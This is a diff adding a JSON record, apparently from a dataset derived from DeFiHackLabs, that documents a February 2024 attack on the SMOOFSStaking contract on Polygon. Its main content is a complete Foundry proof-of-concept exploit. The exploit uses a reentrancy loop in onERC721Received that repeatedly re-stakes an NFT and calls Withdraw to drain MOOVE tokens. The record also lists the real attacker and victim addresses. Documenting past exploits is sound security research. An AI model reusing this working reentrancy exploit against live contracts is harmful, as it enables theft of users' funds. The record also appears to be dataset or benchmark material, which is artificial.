@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240201_smoofsstakin",
+  "slug": "smoofsstaking_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SMOOFSStaking",
+  "attack_date": "2024-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SMOOFSStaking - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : Unclear\n// Attacker : https://polygonscan.com/address/0x149b268b8b8101e2b5df84a601327484cb43221c\n// Attack Contract : https://polygonscan.com/address/0x367120bf791cc03f040e2574aea0ca7790d3d2e5\n// Vuln Contract : https://polygonscan.com/address/0x9d6cb01fb91f8c6616e822cf90a4b3d8eb0569c6\n// One of the attack txs : https://app.blocksec.com/explorer/tx/polygon/0xde51af983193b1be3844934b2937a76c19610ddefcdd3ffcf127db3e68749a50\n\n// @Analysis\n// https://twitter.com/AnciliaInc/status/1762893563103428783\n \n\ninterface ISMOOFSStaking {\n    function Stake(\n        uint256 _tokenId\n    ) external;\n\n    function Withdraw(uint256 _tokenId, bool forceWithTax) external;\n}\n\ncontract ContractTest is Test {\n    ISMOOFSStaking private constant SMOOFSStaking = ISMOOFSStaking(0x757C2d1Ef0942F7a1B9FC1E618Aea3a6F3441A3C);\n    IERC721 private constant Smoofs = IERC721(0x551eC76C9fbb4F705F6b0114d1B79bb154747D38);\n    IERC20 private constant MOOVE = IERC20(0xdb6dAe4B87Be1289715c08385A6Fc1A3D970B09d);\n    address private constant attackContract = 0x367120bf791cC03F040E2574AeA0ca7790D3D2E5;\n    uint256 private constant smoofsTokenId = 2062;\n    uint256 setCount;\n\n    function setUp() public {\n        vm.createSelectFork(\"polygon\", 54_056_707);\n        vm.label(address(SMOOFSStaking), \"SMOOFSStaking\");\n        vm.label(address(Smoofs), \"Smoofs\");\n        vm.label(address(MOOVE), \"MOOVE\");\n        vm.label(attackContract, \"attackContract\");\n    }\n\n    function testExploit() public {\n        // For the purpose of this poc transfer Smoofs NFT token from original attack contract\n        vm.prank(attackContract);\n        Smoofs.transferFrom(attackContract, address(this), smoofsTokenId);\n        Smoofs.approve(address(SMOOFSStaking), smoofsTokenId);\n\n        // Set initial MOOVE token balance of this contract before attack\n        deal(address(MOOVE), address(this), MOOVE.balanceOf(attackContract));\n        MOOVE.approve(address(SMOOFSStaking), type(uint256).max);\n\n        emit log_named_decimal_uint(\n            \"Attacker MOOVE balance before exploit\", MOOVE.balanceOf(address(this)), MOOVE.decimals()\n        );\n        // In my case call to Stake() take some time when I ran POC for the first time.\n        SMOOFSStaking.Stake(smoofsTokenId);\n        SMOOFSStaking.Withdraw(smoofsTokenId, true);\n\n        emit log_named_decimal_uint(\n            \"Attacker MOOVE balance after exploit\", MOOVE.balanceOf(address(this)), MOOVE.decimals()\n        );\n    }\n\n    function onERC721Received(\n        address operator,\n        address from,\n        uint256 tokenId,\n        bytes calldata data\n    ) external returns (bytes4) {\n        while (setCount < 9) {\n            ++setCount;\n            Smoofs.safeTransferFrom(address(this), address(SMOOFSStaking), smoofsTokenId);\n            SMOOFSStaking.Withdraw(smoofsTokenId, true);\n        }\n        return this.onERC721Received.selector;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-02/SMOOFSStaking_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/AnciliaInc/status/1762893563103428783"
+    ]
+  }
+}
